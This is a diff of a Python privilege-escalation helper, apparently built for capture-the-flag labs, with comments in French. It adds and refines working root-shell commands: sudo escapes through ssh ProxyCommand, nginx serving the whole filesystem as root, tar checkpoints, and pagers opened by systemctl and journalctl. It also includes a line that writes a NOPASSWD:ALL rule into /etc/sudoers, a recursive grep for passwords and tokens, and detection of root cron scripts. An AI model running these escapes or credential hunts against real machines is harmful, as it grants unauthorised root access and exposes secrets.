@@ -108,10 +108,21 @@ GTFO_SUDO = {
     "perl": "sudo {p} -e 'exec \"/bin/sh\";'", "awk": "sudo {p} 'BEGIN {{system(\"/bin/sh\")}}'",
     "less": "sudo {p} /etc/profile  # puis !/bin/sh", "more": "sudo {p} /etc/profile  # puis !/bin/sh",
     "man": "sudo {p} man  # puis !/bin/sh", "bash": "sudo {p}", "sh": "sudo {p}",
+    "ssh": "sudo {p} -o ProxyCommand=';/bin/sh 0<&2 1>&2' x   # échappement via ProxyCommand",
     "tee": "echo 'ALL ALL=(ALL) NOPASSWD:ALL' | sudo {p} -a /etc/sudoers",
     "tar": "sudo {p} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+    # nginx démarré en root avec une config qui sert tout le système de fichiers (technique
+    # GTFOBins) : on récupère root.txt via un port d'écoute temporaire, sans toucher à la cible.
+    "nginx": "TF=$(mktemp); printf 'user root;worker_processes 1;pid /tmp/n.pid;events {{}}\\n"
+             "http {{server {{listen 4444;root /;autoindex on;}}}}\\n' > $TF && sudo {p} -c $TF "
+             "&& curl -s http://127.0.0.1:4444/root/root.txt",
 }
 _BIN_IN_TITLE = re.compile(r"\b([A-Za-z][\w.+-]*)\b")
+# systemctl/journalctl ouvrent un pager (less) à l'affichage, quel que soit l'argument : même
+# quand sudoers fixe une commande précise (« status trail.service »), l'échappement marche
+# toujours sur CETTE invocation permise — contrairement à python3/perl, qui ont besoin de
+# changer d'argument pour obtenir un shell.
+PAGER_SUDO_BINS = frozenset({"systemctl", "journalctl"})
 
 # cap_setuid : la commande dépend du langage du binaire (contrairement à sudo/SUID, le
 # binaire tourne déjà sans sudo ni bit -s, la capability suffit à passer root).
@@ -137,22 +148,33 @@ def _finding_command(f: dict) -> str:
     if kind == "sudo" and "NOEXEC" in f.get("why", ""):
         return ("# sudoers impose NOEXEC : pas de shell via ce binaire. "
                 "Exploite sa fonction propre (lire/écrire un fichier privilégié).")
-    if kind == "sudo" and re.search(r"(?i)\bALL\b", title):
+    # Seule la commande autorisée compte : « (ALL : ALL) » est le contexte utilisateur/groupe,
+    # presque toujours présent même quand sudo n'autorise qu'un seul binaire (ex. systemctl, nginx).
+    # Chercher « ALL » dans tout le titre prenait ce contexte pour un accès root complet.
+    if kind == "sudo" and re.match(r"(?i)^sudo (?:NOPASSWD: )?ALL \(", title):
         return "sudo su -   # accès sudo complet (ALL) : shell root direct"
     if kind in ("sudo", "suid"):
         table = GTFO_SUDO if kind == "sudo" else GTFO_SUID
         # sudo sans argument fixé (juste le binaire) : exploitable comme en SUID. Avec un
         # argument (un script précis), sudoers restreint à CE script : pas de GTFOBins générique.
-        bare = kind == "suid" or len(words_ev) == 1
+        # Exception : un joker juste après le binaire (« /usr/bin/ssh * ») laisse les arguments
+        # libres, donc l'échappement GTFOBins reste possible — mais pas « python3 script.py * »,
+        # où le script est figé et seuls SES arguments sont libres.
+        bare = (kind == "suid" or len(words_ev) == 1
+                or (len(words_ev) == 2 and words_ev[1] == "*"))
         raw_bin, key = "", ""
-        if bare:
-            for w in reversed(_BIN_IN_TITLE.findall(title)):
-                # Le titre ne garde que le nom du binaire, parfois versionné (python3.11,
-                # vim.basic, php8.2…) : mot tel quel, puis forme normalisée (_gtfo_key).
-                k = w.lower() if w.lower() in table else gtfo_key(w)
-                if k in table:
-                    raw_bin, key = w, k
-                    break
+        for w in reversed(_BIN_IN_TITLE.findall(title)):
+            # Le titre ne garde que le nom du binaire, parfois versionné (python3.11,
+            # vim.basic, php8.2…) : mot tel quel, puis forme normalisée (_gtfo_key).
+            k = w.lower() if (w.lower() in table or w.lower() in PAGER_SUDO_BINS) else gtfo_key(w)
+            if k in table or k in PAGER_SUDO_BINS:
+                raw_bin, key = w, k
+                break
+        if kind == "sudo" and key in PAGER_SUDO_BINS:
+            allowed = f.get("evidence", "").strip() or raw_bin
+            return f"sudo {allowed}   # un pager (less) s'ouvre : tape !/bin/sh pour un shell root"
+        if not bare:
+            key = ""           # argument fixé : pas de GTFOBins générique (le pager est traité au-dessus)
         if key:
             p = (f.get("evidence", "").strip().split()[0] if kind == "suid" and f.get("evidence", "").startswith("/")
                  else raw_bin)
@@ -251,7 +273,20 @@ def _windows_cat(f: dict) -> str:
 # Détections propres aux quêtes, lues section par section dans la sortie brute de la sonde.
 _CONTAINER = re.compile(r"(?i)/\.dockerenv|docker|kubepods|containerd|lxc")
 _INTERNAL = re.compile(r"(?m)(?:^|\s)(?:127\.0\.0\.1|::1|localhost):(\d{2,5})\b")
-_CRON_ROOT = re.compile(r"^(?:@\w+|(?:[\d*/,\-]+\s+){5})\s*root\s+(\S+)")
+_CRON_ROOT = re.compile(r"^(?:@\w+|(?:[\d*/,\-]+\s+){5})\s*root\s+(.+)$")
+_CRON_INTERPRETERS = {"sh", "bash", "dash", "python", "python3", "python2", "perl", "php", "ruby", "node"}
+
+
+def _cron_script(cmd: str) -> str | None:
+    """Le script réellement exécuté, même lancé via un interpréteur (root ... /bin/bash /opt/x.sh) :
+    sinon il n'était jamais repéré (seul « /bin/bash » était vu, et aussitôt écarté)."""
+    for tok in cmd.split():
+        if tok.startswith("-"):
+            continue
+        if tok.rsplit("/", 1)[-1] in _CRON_INTERPRETERS:
+            continue
+        return tok if tok.startswith("/") else None
+    return None
 _PASSWORD_HUNT = ('grep -rniE "(passw(or)?d|secret|token)[^=:]{0,3}[=:]" /var/www /opt /srv /home '
                   '2>/dev/null | head -n 40')
 
@@ -281,8 +316,8 @@ def _extra_quests(state: State) -> list[dict]:
             out.append(q)
     for line in section(raw, "CRON"):
         m = _CRON_ROOT.match(line)
-        if m and m.group(1).startswith("/") and m.group(1) not in ("/bin/sh", "/bin/bash"):
-            script = m.group(1)
+        script = _cron_script(m.group(1)) if m else None
+        if script:
             out.append(_quest(f"side:cron:{script}", "privesc", "medium", f"Tâche cron root : {script}",
                               "Si le script (ou son dossier) est modifiable, root l'exécute pour toi.",
                               f"ls -la {shlex.quote(script)}"))
